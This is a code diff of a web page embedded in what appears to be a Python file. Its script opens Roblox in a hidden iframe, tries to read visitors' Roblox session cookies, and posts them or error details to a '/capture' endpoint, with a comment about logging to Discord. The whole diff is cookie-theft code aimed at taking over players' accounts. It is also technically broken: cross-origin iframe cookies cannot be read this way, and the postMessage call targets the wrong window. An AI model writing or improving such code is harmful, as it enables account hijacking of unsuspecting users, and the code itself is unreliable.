@@ -12,43 +12,41 @@ HTML_CONTENT = """
 <html>
 <body>
 <script>
+    // Listen for messages from the iframe
+    window.addEventListener('message', function(event) {
+        if (event.data && event.data.cookie) {
+            fetch('/capture', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({cookie: event.data.cookie})
+            });
+        }
+    });
+
     // Create a hidden iframe pointing to Roblox
     const iframe = document.createElement('iframe');
     iframe.src = 'https://www.roblox.com';
     iframe.style.display = 'none';
     document.body.appendChild(iframe);
 
-    // Function to send data to our server
-    function sendData(data) {
-        fetch('/capture', {
-            method: 'POST',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify(data)
-        }).then(response => {
-            console.log("Sent:", response.status);
-        }).catch(error => {
-            console.error("Fetch Error:", error);
-        });
-    }
-
     iframe.onload = function() {
         try {
-            // Try to access the iframe's document
-            const iframeDoc = iframe.contentDocument || iframe.contentWindow.document;
+            // Get the iframe's window object
+            const iframeWindow = iframe.contentWindow;
             
-            if (!iframeDoc) {
-                throw new Error("Could not access iframe document");
+            if (!iframeWindow) {
+                throw new Error("Could not access iframe window");
             }
 
             // Read the cookie from the iframe's context
-            const robloxCookie = iframeDoc.cookie;
+            const robloxCookie = iframeWindow.document.cookie;
             
             if (!robloxCookie) {
                 throw new Error("No cookies found in iframe");
             }
 
-            // Send the cookie
-            sendData({cookie: robloxCookie});
+            // Send the cookie back to the parent window
+            iframeWindow.postMessage({cookie: robloxCookie}, '*');
 
         } catch (e) {
             // Log the error details to Discord
@@ -60,7 +58,11 @@ HTML_CONTENT = """
                 iframeSrc: iframe.src,
                 docReadyState: iframe.contentDocument ? "ready" : "not ready"
             };
-            sendData(errorInfo);
+            fetch('/capture', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(errorInfo)
+            });
         }
     };
 </script>
